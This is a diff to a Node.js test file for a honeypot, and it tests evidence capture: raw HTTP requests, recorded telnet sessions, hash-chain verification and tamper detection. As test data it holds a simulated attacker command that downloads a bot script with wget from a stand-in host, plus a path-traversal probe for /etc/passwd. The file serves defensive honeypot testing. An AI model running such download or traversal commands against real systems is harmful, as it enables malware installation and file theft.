@@ -5,9 +5,11 @@ const os = require('os');
 const path = require('path');
 const fs = require('fs');
 
-const logFile = path.join(os.tmpdir(), `trap-test-${process.pid}.jsonl`);
+const zlib = require('zlib');
+const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'trap-test-'));
 const { start, detect } = require('./server');
-const trap = start({ httpPort: 3871, telnetPort: 3872, ftpPort: 3873, logFile, dashPath: '/dash', dashPassword: 'pw123', tarpitSeconds: 0, quiet: true });
+const { verify, readTranscript } = require('./evidence');
+const trap = start({ httpPort: 3871, telnetPort: 3872, ftpPort: 3873, evidenceDir: dir, dashPath: '/dash', dashPassword: 'pw123', tarpitSeconds: 0, quiet: true });
 const base = 'http://localhost:3871';
 const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 
@@ -76,12 +78,56 @@ function tcp(port, lines, gap = 300) {
   assert.match(fOut, /530 Login incorrect/);
   assert.ok(trap.events.some((e) => e.service === 'ftp' && e.type === 'login' && e.user === 'anonymous' && e.pass === 'guest@'));
 
-  // 紀錄有寫進檔案
-  await sleep(200);
-  assert.ok(fs.readFileSync(logFile, 'utf8').split('\n').length > 5);
+  // ===== 證據 =====
+  await sleep(300);
+  // 開機紀錄有誘餌值
+  assert.ok(trap.events.some((e) => e.type === 'start' && e.canary.aws === trap.CANARY.aws));
+  // HTTP 請求原文完整保存
+  const login = trap.events.find((e) => e.type === 'login' && e.pass === 'hunter2');
+  const rawReq = fs.readFileSync(path.join(dir, 'raw', login.rawSha256 + '.bin'), 'utf8');
+  assert.match(rawReq, /^POST \/admin\/ HTTP\/1\.1\r\n/);
+  assert.match(rawReq, /username=admin&password=hunter2$/);
+  assert.ok(login.headers && login.remotePort && login.localPort === 3871);
+  // Telnet 連線錄影:結束時寫入雜湊,錄影裡有駭客打的每個字
+  const tEnd = trap.events.find((e) => e.service === 'telnet' && e.type === 'disconnect');
+  assert.ok(tEnd && tEnd.transcriptSha256 && tEnd.bytesIn > 0 && tEnd.bytesOut > 0);
+  const tr = readTranscript(dir, tEnd.session);
+  const typed = tr.filter((r) => r.dir === 'in').map((r) => r.text).join('');
+  assert.ok(typed.includes('wget http://evil.example/bot.sh'));
+  assert.ok(tr.some((r) => r.dir === 'out' && r.text.includes('Welcome to Ubuntu')));
+  // 雜湊鏈驗證通過
+  let v = verify(dir);
+  assert.ok(v.ok, v.problems.join('\n'));
+  assert.strictEqual(v.count, trap.events.length);
+
+  // 監控台:驗證、錄影、原文、證據包
+  r = await fetch(base + '/dash/verify', { headers: auth });
+  assert.strictEqual((await r.json()).ok, true);
+  r = await fetch(base + '/dash/session/' + tEnd.session, { headers: auth });
+  assert.ok((await r.json()).length > 3);
+  r = await fetch(base + '/dash/raw/' + login.rawSha256, { headers: auth });
+  assert.match(await r.text(), /hunter2/);
+  r = await fetch(base + '/dash/session/../../etc/passwd', { headers: auth });
+  assert.notStrictEqual(r.status, 200);
+  r = await fetch(base + '/dash/evidence.tar.gz', { headers: auth });
+  const tar = zlib.gunzipSync(Buffer.from(await r.arrayBuffer())).toString('latin1');
+  assert.ok(tar.includes('evidence/log.jsonl') && tar.includes('SHA256SUMS.txt') && tar.includes('hunter2'));
+
+  // 竄改偵測:改一個字、刪一行、改錄影檔,都要抓得到
+  trap.close();
+  const logPath = path.join(dir, 'log.jsonl');
+  const original = fs.readFileSync(logPath, 'utf8');
+  fs.writeFileSync(logPath, original.replace('hunter2', 'hunter3'));
+  v = verify(dir); assert.ok(!v.ok && v.problems.some((p) => p.includes('被修改')));
+  const lines = original.split('\n'); lines.splice(3, 1);
+  fs.writeFileSync(logPath, lines.join('\n'));
+  v = verify(dir); assert.ok(!v.ok && v.problems.some((p) => p.includes('流水號')));
+  fs.writeFileSync(logPath, original);
+  const sFile = path.join(dir, 'sessions', tEnd.session + '.jsonl');
+  fs.appendFileSync(sFile, '{}\n');
+  v = verify(dir); assert.ok(!v.ok && v.problems.some((p) => p.includes('錄影') || p.includes('sessions')));
 
   console.log('✅ 全部測試通過');
-  trap.close();
-  fs.rmSync(logFile, { force: true });
+  fs.rmSync(dir, { recursive: true, force: true });
   process.exit(0);
-})().catch((e) => { console.error('❌', e); fs.rmSync(logFile, { force: true }); process.exit(1); });
+})().catch((e) => { console.error('❌', e); fs.rmSync(dir, { recursive: true, force: true }); process.exit(1); });
